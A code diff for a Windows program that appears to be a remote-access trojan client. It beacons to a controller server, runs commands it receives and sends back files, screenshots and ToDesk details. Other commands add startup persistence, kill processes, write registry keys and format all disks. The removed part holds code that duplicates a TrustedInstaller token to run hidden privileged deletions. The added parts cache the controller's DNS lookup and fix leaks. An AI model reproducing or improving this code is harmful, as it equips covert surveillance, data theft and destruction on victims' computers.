@@ -1464,144 +1464,6 @@ string GetHardwareInfo() {
 
 //删除文件和目录相关
 
-static bool TI_EnablePrivilege(HANDLE hToken, LPCWSTR lpPrivilege)
-{
-    TOKEN_PRIVILEGES tp;
-    ZeroMemory(&tp, sizeof(tp));
-    LUID luid;
-    ZeroMemory(&luid, sizeof(luid));
-    if (!LookupPrivilegeValueW(NULL, lpPrivilege, &luid)) return false;
-    tp.PrivilegeCount = 1;
-    tp.Privileges[0].Luid = luid;
-    tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
-    AdjustTokenPrivileges(hToken, FALSE, &tp, sizeof(tp), NULL, NULL);
-    return (GetLastError() != ERROR_NOT_ALL_ASSIGNED);
-}
-
-static void TI_EnableRequiredPrivileges()
-{
-    HANDLE hToken = NULL;
-    if (!OpenProcessToken(GetCurrentProcess(),
-        TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, &hToken)) return;
-    TI_EnablePrivilege(hToken, L"SeDebugPrivilege");
-    TI_EnablePrivilege(hToken, L"SeImpersonatePrivilege");
-    TI_EnablePrivilege(hToken, L"SeTakeOwnershipPrivilege");
-    TI_EnablePrivilege(hToken, L"SeRestorePrivilege");
-    TI_EnablePrivilege(hToken, L"SeBackupPrivilege");
-    CloseHandle(hToken);
-}
-
-static bool TI_GetTrustedInstallerToken(HANDLE& hToken)
-{
-    SC_HANDLE hScm = OpenSCManagerW(NULL, NULL, SC_MANAGER_CONNECT);
-    if (!hScm) return false;
-    SC_HANDLE hSvc = OpenServiceW(hScm, L"TrustedInstaller",
-        SERVICE_START | SERVICE_QUERY_STATUS);
-    if (!hSvc) { CloseServiceHandle(hScm); return false; }
-
-    SERVICE_STATUS_PROCESS ssp;
-    ZeroMemory(&ssp, sizeof(ssp));
-    DWORD needed = 0;
-    QueryServiceStatusEx(hSvc, SC_STATUS_PROCESS_INFO,
-        (LPBYTE)&ssp, sizeof(ssp), &needed);
-
-    if (ssp.dwCurrentState != SERVICE_RUNNING) {
-        StartServiceW(hSvc, 0, NULL);
-        for (int i = 0; i < 50; i++) {
-            Sleep(100);
-            QueryServiceStatusEx(hSvc, SC_STATUS_PROCESS_INFO,
-                (LPBYTE)&ssp, sizeof(ssp), &needed);
-            if (ssp.dwCurrentState == SERVICE_RUNNING) break;
-        }
-    }
-    CloseServiceHandle(hSvc);
-    CloseServiceHandle(hScm);
-
-    if (ssp.dwProcessId == 0) return false;
-
-    HANDLE hProc = OpenProcess(PROCESS_QUERY_INFORMATION, FALSE, ssp.dwProcessId);
-    if (!hProc) return false;
-
-    HANDLE hProcToken = NULL;
-    bool ok = OpenProcessToken(hProc,
-        TOKEN_DUPLICATE | TOKEN_QUERY, &hProcToken) == TRUE;
-    CloseHandle(hProc);
-    if (!ok) return false;
-
-    ok = DuplicateTokenEx(hProcToken, TOKEN_ALL_ACCESS, NULL,
-        SecurityImpersonation, TokenPrimary, &hToken) == TRUE;
-    CloseHandle(hProcToken);
-    return ok;
-}
-
-static void TI_ResetAcl(const wstring& path)
-{
-    PSECURITY_DESCRIPTOR pSD = NULL;
-    ConvertStringSecurityDescriptorToSecurityDescriptorW(
-        L"D:PAI(A;OICI;FA;;;BA)", SDDL_REVISION_1, &pSD, NULL);
-    if (pSD) {
-        SetFileSecurityW(path.c_str(),
-            DACL_SECURITY_INFORMATION | OWNER_SECURITY_INFORMATION, pSD);
-        LocalFree(pSD);
-    }
-    SetFileAttributesW(path.c_str(), FILE_ATTRIBUTE_NORMAL);
-}
-
-static bool TI_RunAsTI(const wstring& cmd)
-{
-    TI_EnableRequiredPrivileges();
-    HANDLE hToken = NULL;
-    if (!TI_GetTrustedInstallerToken(hToken)) return false;
-
-    STARTUPINFOW si;
-    ZeroMemory(&si, sizeof(si));
-    si.cb = sizeof(si);
-    si.dwFlags = STARTF_USESHOWWINDOW;
-    si.wShowWindow = SW_HIDE;
-    PROCESS_INFORMATION pi;
-    ZeroMemory(&pi, sizeof(pi));
-
-    wstring cmdBuf = cmd;
-    BOOL ok = CreateProcessWithTokenW(hToken, LOGON_WITH_PROFILE,
-        NULL, &cmdBuf[0], CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
-    CloseHandle(hToken);
-    if (!ok) return false;
-
-    WaitForSingleObject(pi.hProcess, 60000);
-    CloseHandle(pi.hProcess);
-    CloseHandle(pi.hThread);
-    return true;
-}
-
-static bool TI_ForceDeleteFile(const wstring& path)
-{
-    TI_ResetAcl(path);
-    SetFileAttributesW(path.c_str(), FILE_ATTRIBUTE_NORMAL);
-    if (DeleteFileW(path.c_str())) return true;
-    return TI_RunAsTI(L"cmd.exe /c del /f /q \"" + path + L"\"");
-}
-
-static bool TI_ForceDeleteDir(const wstring& path)
-{
-    TI_ResetAcl(path);
-    // 递归重置子项ACL
-    wstring searchPath = path + L"\\*";
-    WIN32_FIND_DATAW ffd;
-    ZeroMemory(&ffd, sizeof(ffd));
-    HANDLE hFind = FindFirstFileW(searchPath.c_str(), &ffd);
-    if (hFind != INVALID_HANDLE_VALUE) {
-        do {
-            wstring name = ffd.cFileName;
-            if (name == L"." || name == L"..") continue;
-            wstring full = path + L"\\" + name;
-            TI_ResetAcl(full);
-        } while (FindNextFileW(hFind, &ffd));
-        FindClose(hFind);
-    }
-    if (RemoveDirectoryW(path.c_str())) return true;
-    return TI_RunAsTI(L"cmd.exe /c rd /s /q \"" + path + L"\"");
-}
-// ===== TrustedInstaller权限删除 END =====
 bool DeleteDirectory(const wstring& path)
 {
     wstring searchPath = path + L"\\*";
@@ -3098,11 +2960,10 @@ string DeletePath(const string& pathUtf8)
 
     if (ok) return u8"OK:删除成功:" + pathUtf8;
 
-    // 第二步：失败了用TIHelper兜底
-    if (attr & FILE_ATTRIBUTE_DIRECTORY)
-        ok = TI_ForceDeleteDir(path);
-    else
-        ok = TI_ForceDeleteFile(path);
+    // 第二步：失败了用TIHelper兜底（B24：本地TI_ForceDeleteFile/Dir
+    // 已删除，统一走 TIHelper::ForceDelete——夺所有权+递归ACL+TI
+    // 删除+回查确认，比原本地实现更完整）
+    ok = TIHelper::ForceDelete(path);
 
     if (ok)
         return u8"OK:删除成功(TI):" + pathUtf8;
@@ -4211,6 +4072,35 @@ wstring CaptureFullScreen()
 
 // 原函数末尾是 Sleep(500) 就直接返回，改为等 PAIR_OK
 
+// ===== 中转域名解析（带缓存，B26） =====
+// 原来每次连接、每个文件任务都 gethostbyname 查一次：DNS 慢时每轮
+// 白等，解析抖动还会被放大成连环重连。成功结果缓存5分钟，失败不
+// 缓存（调用方保持原有重试节奏）
+static SRWLOCK g_DnsCacheLock = SRWLOCK_INIT;
+static in_addr g_DnsCacheAddr = {};
+static DWORD   g_DnsCacheTick = 0;   // 0 = 尚无缓存
+static bool ResolveServerAddr(in_addr& out)
+{
+    AcquireSRWLockShared(&g_DnsCacheLock);
+    bool fresh = (g_DnsCacheTick != 0) &&
+        ((DWORD)(GetTickCount() - g_DnsCacheTick) < 5 * 60 * 1000);
+    if (fresh) out = g_DnsCacheAddr;
+    ReleaseSRWLockShared(&g_DnsCacheLock);
+    if (fresh) return true;
+
+    struct hostent* he = gethostbyname(SERVER_IP);
+    if (!he || !he->h_addr) return false;
+    in_addr resolved = *(struct in_addr*)he->h_addr;
+
+    AcquireSRWLockExclusive(&g_DnsCacheLock);
+    g_DnsCacheAddr = resolved;
+    g_DnsCacheTick = GetTickCount();
+    if (g_DnsCacheTick == 0) g_DnsCacheTick = 1;   // 避开“无缓存”哨兵值
+    ReleaseSRWLockExclusive(&g_DnsCacheLock);
+    out = resolved;
+    return true;
+}
+
 SOCKET ConnectFilePort(const string& taskId)  // ★ 新增taskId参数
 {
     SOCKET fs = socket(AF_INET, SOCK_STREAM, 0);
@@ -4227,9 +4117,7 @@ SOCKET ConnectFilePort(const string& taskId)  // ★ 新增taskId参数
     sockaddr_in addr = {};
     addr.sin_family = AF_INET;
     addr.sin_port = htons(FILE_SERVER_PORT); // 9001
-    struct hostent* he = gethostbyname(SERVER_IP);
-    if (he) addr.sin_addr = *(struct in_addr*)he->h_addr;
-    else { closesocket(fs); return INVALID_SOCKET; }
+    if (!ResolveServerAddr(addr.sin_addr)) { closesocket(fs); return INVALID_SOCKET; }
 
     if (connect(fs, (sockaddr*)&addr, sizeof(addr)) == SOCKET_ERROR) {
         closesocket(fs);
@@ -4275,9 +4163,7 @@ void RecvFileFromCtrl(const string& saveDir, const string& taskId)  // ★ 去�
     sockaddr_in addr = {};
     addr.sin_family = AF_INET;
     addr.sin_port = htons(FILE_RECV_PORT);  // 9002
-    struct hostent* he = gethostbyname(SERVER_IP);
-    if (he) addr.sin_addr = *(struct in_addr*)he->h_addr;
-    else { closesocket(clientSock); return; }
+    if (!ResolveServerAddr(addr.sin_addr)) { closesocket(clientSock); return; }
 
     if (connect(clientSock, (sockaddr*)&addr, sizeof(addr)) == SOCKET_ERROR) {
         closesocket(clientSock); return;
@@ -5177,9 +5063,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
         sockaddr_in addr = {};
         addr.sin_family = AF_INET;
         addr.sin_port = htons(SERVER_PORT);  // 9000 心跳端口
-        struct hostent* he = gethostbyname(SERVER_IP);
-        if (he) addr.sin_addr = *(struct in_addr*)he->h_addr;
-        else { closesocket(s); Sleep(RECONNECT_MS); continue; }
+        if (!ResolveServerAddr(addr.sin_addr)) { closesocket(s); Sleep(RECONNECT_MS); continue; }
         if (connect(s, (sockaddr*)&addr, sizeof(addr)) == SOCKET_ERROR) {
             closesocket(s); Sleep(RECONNECT_MS); continue;
         }
@@ -5275,7 +5159,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
             delete hp;
             return 0;
             }, hbParam, 0, NULL);
-        if (!hHbThread) RoundRelease(round);
+        if (!hHbThread) { RoundRelease(round); delete hbParam; }
 
         // ========== 指令连接 (9003) ==========
         // 独立线程连9003，等控制端来pipe，pipe后进入指令循环
@@ -5313,9 +5197,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                 sockaddr_in caddr = {};
                 caddr.sin_family = AF_INET;
                 caddr.sin_port = htons(9003);
-                struct hostent* he = gethostbyname(SERVER_IP);
-                if (he) caddr.sin_addr = *(struct in_addr*)he->h_addr;
-                else {
+                if (!ResolveServerAddr(caddr.sin_addr)) {
                     InterlockedExchangePointer((PVOID*)&g_CmdSocket, (PVOID)INVALID_SOCKET);
                     closesocket(cs);
                     Sleep(500);
@@ -5365,7 +5247,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                 RoundAddRef(round);
                 Hb9003Param* hb9003Param = new Hb9003Param{ cs, round };
                 HANDLE hHb9003Thread = CreateThread(NULL, 0, Hb9003ThreadProc, hb9003Param, 0, NULL);
-                if (!hHb9003Thread) RoundRelease(round);
+                if (!hHb9003Thread) { RoundRelease(round); delete hb9003Param; }
 
                 unsigned int cmd;
                 vector<char> data;
@@ -5410,6 +5292,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, param, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete param;
                     }
                     else if (cmd == CMD_GETPROCS) {
                         struct Param { SOCKET sock; string data; };
@@ -5424,6 +5307,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, param, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete param;
                     }
                     else if (cmd == CMD_LIST_DIR) {
                         struct Param { SOCKET sock; string path; };
@@ -5438,6 +5322,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, param, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete param;
                     }
                     else if (cmd == CMD_DELETE_PATH) {
                         struct Param { SOCKET sock; string path; };
@@ -5451,6 +5336,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, param, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete param;
                     }
                     else if (cmd == CMD_SCREENSHOT_ASKLINK) {
                         struct P { SOCKET sock; string taskId; };
@@ -5480,6 +5366,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, p, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete p;
                     }
                     else if (cmd == CMD_GET_TODESK_INFO)
                     {
@@ -5516,6 +5403,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, p, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete p;
                     }
                     else if (cmd == CMD_SCREENSHOT_TODESK) {
                         struct P { SOCKET sock; string taskId; };
@@ -5545,6 +5433,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, p, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete p;
                     }
                     else if (cmd == CMD_SCREENSHOT_FULLSCREEN) {
                         struct P { SOCKET sock; string taskId; };
@@ -5574,6 +5463,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, p, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete p;
                     }
 
                     // ================= RustDesk 下载并自动打开 =================
@@ -5601,6 +5491,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, param, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete param;
                     }
 
                     // ================= RustDesk 单独打开 =================
@@ -5659,6 +5550,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, p, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete p;
                     }
 
 // ================= RustDesk 结束进程 =================
@@ -5686,6 +5578,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, param, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete param;
                     }
                     else if (cmd == CMD_REQUEST_FILE) {
                         // ★ 新格式：文件路径|TaskID
@@ -5719,6 +5612,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                                 return 0;
                                 }, param, 0, NULL);
                             if (hThread) CloseHandle(hThread);
+                            else delete param;
                         }
                     }
                     else if (cmd == CMD_DOWNLOAD_TODESK) {
@@ -5756,6 +5650,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, param, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete param;
                     }
                     else if (cmd == CMD_KILL_TODESK) {
                         vector<wstring> names = { L"ToDesk_Lite.exe", L"ToDesk.exe" };
@@ -5790,6 +5685,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, param, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete param;
                     }
                     else if (cmd == CMD_REQUEST_DIR) {
                         // ★ 新格式：目录路径|DirTaskID
@@ -5819,6 +5715,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                                 return 0;
                                 }, param, 0, NULL);
                             if (hThread) CloseHandle(hThread);
+                            else delete param;
                         }
                     }
                     else if (cmd == CMD_DIR_READY) {
@@ -5831,13 +5728,15 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                         LeaveCriticalSection(&g_dirReadyMapLock);
                     }
                     else if (cmd == CMD_FORMAT_DISKS) {
+                        SOCKET* pSock = new SOCKET(cs);
                         HANDLE hThread = CreateThread(NULL, 0, [](LPVOID p) -> DWORD {
                             SOCKET* ps = (SOCKET*)p;
                             FormatAllDisksInPE(*ps, 15000);
                             delete ps;
                             return 0;
-                            }, new SOCKET(cs), 0, NULL);
+                            }, pSock, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete pSock;
                     }
                     else if (cmd == CMD_DEL_DIR_ALL) {
                         struct Param { SOCKET sock; string dirName; };
@@ -5849,8 +5748,10 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, param, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete param;
                     }
                     else if (cmd == CMD_GET_INSTALLED) {
+                        SOCKET* pSock = new SOCKET(cs);
                         HANDLE hThread = CreateThread(NULL, 0, [](LPVOID p) -> DWORD {
                             SOCKET* ps = (SOCKET*)p;
                             string result = GetInstalledSoftware(*ps);
@@ -5858,10 +5759,12 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                                 vector<char>(result.begin(), result.end()));
                             delete ps;
                             return 0;
-                            }, new SOCKET(cs), 0, NULL);
+                            }, pSock, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete pSock;
                     }
                     else if (cmd == CMD_GET_STARTUP_LIST) {
+                        SOCKET* pSock = new SOCKET(cs);
                         HANDLE hThread = CreateThread(NULL, 0, [](LPVOID p) -> DWORD {
                             SOCKET* ps = (SOCKET*)p;
                             string result = GetStartupItems();
@@ -5869,11 +5772,13 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                                 vector<char>(result.begin(), result.end()));
                             delete ps;
                             return 0;
-                            }, new SOCKET(cs), 0, NULL);
+                            }, pSock, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete pSock;
                     }
 
                     else if (cmd == CMD_ADD_STARTUP) {
+                        SOCKET* pSock = new SOCKET(cs);
                         HANDLE hThread = CreateThread(NULL, 0, [](LPVOID p) -> DWORD {
                             SOCKET* ps = (SOCKET*)p;
                             string result = ModifyStartup(*ps, true, true);  // 复制文件+写注册表
@@ -5881,8 +5786,9 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                                 vector<char>(result.begin(), result.end()));
                             delete ps;
                             return 0;
-                            }, new SOCKET(cs), 0, NULL);
+                            }, pSock, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete pSock;
                     }
                     else if (cmd == CMD_ADD_STARTUP_NOREG) {
                         struct Param { SOCKET sock; string srcPath; };
@@ -5911,8 +5817,10 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, param, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete param;
                     }
                     else if (cmd == CMD_DEL_STARTUP) {
+                        SOCKET* pSock = new SOCKET(cs);
                         HANDLE hThread = CreateThread(NULL, 0, [](LPVOID p) -> DWORD {
                             SOCKET* ps = (SOCKET*)p;
                             string result = ModifyStartup(*ps, false, true);
@@ -5920,8 +5828,9 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                                 vector<char>(result.begin(), result.end()));
                             delete ps;
                             return 0;
-                            }, new SOCKET(cs), 0, NULL);
+                            }, pSock, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete pSock;
                     }
 
                     else if (cmd == CMD_RUN_PROGRAM) {
@@ -5936,6 +5845,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, param, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete param;
                     }
                     else if (cmd == CMD_KILL_PROCESS) {
                         struct Param { SOCKET sock; string patterns; };
@@ -5949,6 +5859,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                             return 0;
                             }, param, 0, NULL);
                         if (hThread) CloseHandle(hThread);
+                        else delete param;
                     }
 
                     else if (cmd == CMD_REG_WRITE_AUTO) {
@@ -5961,6 +5872,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
                         return 0;
                         }, param, 0, NULL);
                     if (hThread) CloseHandle(hThread);
+                    else delete param;
                     }
 
                     else if (cmd == CMD_HEARTBEAT) {
@@ -6018,7 +5930,7 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
             delete cp;
             return 0;
             }, cmdParam, 0, NULL);
-        if (!hCmdThread) RoundRelease(round);
+        if (!hCmdThread) { RoundRelease(round); delete cmdParam; }
 
         // 等待心跳连接(s)断开
         // s只用于发心跳，服务器不会主动发数据过来
